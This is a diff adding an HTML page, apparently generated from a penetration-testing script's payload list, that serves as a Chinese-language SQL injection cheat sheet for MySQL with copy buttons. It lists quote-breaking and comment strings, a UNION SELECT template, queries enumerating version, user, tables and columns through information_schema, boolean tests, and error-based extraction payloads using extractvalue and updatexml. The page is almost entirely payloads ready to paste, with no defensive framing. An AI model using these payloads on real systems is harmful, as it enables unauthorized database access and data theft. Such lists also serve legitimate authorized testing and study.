@@ -1,0 +1,39 @@
+<!doctype html><html lang="zh-CN"><head><meta charset="utf-8">
+<title>注入速查卡</title>
+<style>
+:root{--bg:#090a0b;--panel:#0e1013;--line:#1e2228;--fg:#e6e9ef;--dim:#8b929e;--acc:#8b5cf6;--ok:#3ddc97}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--fg);font:14px/1.6 -apple-system,"Segoe UI",system-ui,sans-serif}
+header{position:sticky;top:0;z-index:9;background:linear-gradient(180deg,#0e1013,#090a0b);border-bottom:1px solid var(--line);padding:14px 22px;display:flex;gap:14px;align-items:baseline;flex-wrap:wrap}
+header h1{margin:0;font-size:17px}
+header .meta{color:var(--dim);font-size:12px}
+header input{margin-left:auto;background:var(--panel);border:1px solid var(--line);border-radius:8px;color:var(--fg);padding:7px 11px;width:240px;outline:none;font-size:13px}
+header input:focus{border-color:var(--acc)}
+main{padding:18px 22px 60px;max-width:1180px}
+h1.db{font-size:14px;color:var(--acc);margin:26px 0 8px;letter-spacing:.5px;text-transform:uppercase}
+section{background:var(--panel);border:1px solid var(--line);border-radius:11px;margin:0 0 12px;overflow:hidden}
+section h2{margin:0;padding:10px 14px;font-size:13px;font-weight:600;border-bottom:1px solid var(--line);display:flex;gap:9px;align-items:center}
+section h2 .n{color:var(--dim);font-weight:400;font-size:11.5px}
+section h2 .q{margin-left:auto;background:#0a0c0e;border:1px solid var(--line);border-radius:6px;color:var(--fg);font-size:12px;padding:4px 8px;width:150px;outline:none}
+table{width:100%;border-collapse:collapse}
+td{padding:7px 14px;border-top:1px solid #14171b;vertical-align:top}
+tr:first-child td{border-top:0}
+td.g{color:var(--dim);font-size:12px;white-space:nowrap;width:130px}
+td.k code{color:#a78bfa;font-size:12px}
+td.v{position:relative}
+td.v code{font-family:ui-monospace,Consolas,monospace;font-size:12.5px;color:#cfd6e4;word-break:break-all}
+.cp{float:right;opacity:0;margin-left:12px;background:#1a1f26;border:1px solid var(--line);color:var(--dim);border-radius:6px;font-size:11px;padding:2px 7px;cursor:pointer}
+td.v:hover .cp{opacity:1}
+.cp:hover{color:var(--ok);border-color:#2c4a3c}
+mark{background:rgba(139,92,246,.45);color:#fff;border-radius:3px}
+footer{color:var(--dim);font-size:12px;padding:0 22px 30px}
+</style></head><body>
+<header><h1>注入速查卡</h1><span class="meta">73 条 · 生成于 2026-12-09 16:36</span>
+<input placeholder="全表过滤，比如 union / sleep" oninput="fltAll(this)"></header>
+<main><section><h2>mysql<span class="n">19</span><input class="q" placeholder="过滤…" oninput="flt(this)"></h2><table><tr><td class="g">闭合与注释</td><td class="k"><code>quote</code></td><td class="v" data-v="&#x27;"><code>&#x27;</code><button class="cp" onclick="cp(this)">复制</button></td></tr><tr><td class="g">闭合与注释</td><td class="k"><code>quote</code></td><td class="v" data-v="&quot;"><code>&quot;</code><button class="cp" onclick="cp(this)">复制</button></td></tr><tr><td class="g">闭合与注释</td><td class="k"><code>quote</code></td><td class="v" data-v="\"><code>\</code><button class="cp" onclick="cp(this)">复制</button></td></tr><tr><td class="g">闭合与注释</td><td class="k"><code>quote</code></td><td class="v" data-v="&#x27;)"><code>&#x27;)</code><button class="cp" onclick="cp(this)">复制</button></td></tr><tr><td class="g">闭合与注释</td><td class="k"><code>quote</code></td><td class="v" data-v="&#x27;))"><code>&#x27;))</code><button class="cp" onclick="cp(this)">复制</button></td></tr><tr><td class="g">闭合与注释</td><td class="k"><code>quote</code></td><td class="v" data-v="&#x27; -- -"><code>&#x27; -- -</code><button class="cp" onclick="cp(this)">复制</button></td></tr><tr><td class="g">闭合与注释</td><td class="k"><code>quote</code></td><td class="v" data-v="&#x27;#"><code>&#x27;#</code><button class="cp" onclick="cp(this)">复制</button></td></tr><tr><td class="g">闭合与注释</td><td class="k"><code>quote</code></td><td class="v" data-v="&#x27;/*"><code>&#x27;/*</code><button class="cp" onclick="cp(this)">复制</button></td></tr><tr><td class="g">联合查询模板</td><td class="k"><code>union_cols</code></td><td class="v" data-v="UNION SELECT {cols}-- -"><code>UNION SELECT {cols}-- -</code><button class="cp" onclick="cp(this)">复制</button></td></tr><tr><td class="g">看版本</td><td class="k"><code>version</code></td><td class="v" data-v="SELECT VERSION()"><code>SELECT VERSION()</code><button class="cp" onclick="cp(this)">复制</button></td></tr><tr><td class="g">看库名</td><td class="k"><code>db</code></td><td class="v" data-v="SELECT DATABASE()"><code>SELECT DATABASE()</code><button class="cp" onclick="cp(this)">复制</button></td></tr><tr><td class="g">看用户</td><td class="k"><code>user</code></td><td class="v" data-v="SELECT CONCAT(USER(),0x3a,CURRENT_USER())"><code>SELECT CONCAT(USER(),0x3a,CURRENT_USER())</code><button class="cp" onclick="cp(this)">复制</button></td></tr><tr><td class="g">列表</td><td class="k"><code>tables</code></td><td class="v" data-v="SELECT GROUP_CONCAT(table_name SEPARATOR 0x2c) FROM information_schema.tables WHERE table_schema=DATABASE()"><code>SELECT GROUP_CONCAT(table_name SEPARATOR 0x2c) FROM information_schema.tables WHERE table_schema=DATABASE()</code><button class="cp" onclick="cp(this)">复制</button></td></tr><tr><td class="g">列字段</td><td class="k"><code>columns</code></td><td class="v" data-v="SELECT GROUP_CONCAT(column_name SEPARATOR 0x2c) FROM information_schema.columns WHERE table_name=0x{h}"><code>SELECT GROUP_CONCAT(column_name SEPARATOR 0x2c) FROM information_schema.columns WHERE table_name=0x{h}</code><button class="cp" onclick="cp(this)">复制</button></td></tr><tr><td class="g">字符串拼接</td><td class="k"><code>concat</code></td><td class="v" data-v="CONCAT({a},0x3a,{b})"><code>CONCAT({a},0x3a,{b})</code><button class="cp" onclick="cp(this)">复制</button></td></tr><tr><td class="g">真条件</td><td class="k"><code>true</code></td><td class="v" data-v="AND 1=1"><code>AND 1=1</code><button class="cp" onclick="cp(this)">复制</button></td></tr><tr><td class="g">假条件</td><td class="k"><code>false</code></td><td class="v" data-v="AND 1=2"><code>AND 1=2</code><button class="cp" onclick="cp(this)">复制</button></td></tr><tr><td class="g">报错回显</td><td class="k"><code>error</code></td><td class="v" data-v="AND extractvalue(1,concat(0x7e,({q})))"><code>AND extractvalue(1,concat(0x7e,({q})))</code><button class="cp" onclick="cp(this)">复制</button></td></tr><tr><td class="g">报错回显（备选）</td><td class="k"><code>error_alt</code></td><td class="v" data-v="AND updatexml(1,concat(0x7e,({q})),1)"><code>AND updatexml(1,concat(0x7e,({q})),1)</code><button class="cp" onclick="cp(this)">复制</button></td></tr></table></section></main>
+<footer>这份文件由 <code>12_report/cheatsheet_gen.py</code> 生成，源数据在 <code>sqli_common.py</code> 的 PAYLOADS。改 payload 请改那里再重跑脚本。</footer>
+<script>
+function cp(b){var t=b.parentNode.querySelector("code").innerText;navigator.clipboard.writeText(t);b.textContent="已复制";setTimeout(function(){b.textContent="复制"},900);}
+function flt(inp){var q=inp.value.toLowerCase(),sec=inp.closest("section");sec.querySelectorAll("tbody tr, tr").forEach(function(r){if(r.querySelector("td.g"))r.style.display=r.innerText.toLowerCase().indexOf(q)>=0?"":"none";});}
+function fltAll(inp){var q=inp.value.toLowerCase();document.querySelectorAll("td.v").forEach(function(td){var tr=td.parentNode;tr.style.display=tr.innerText.toLowerCase().indexOf(q)>=0?"":"none";});}
+</script></body></html>
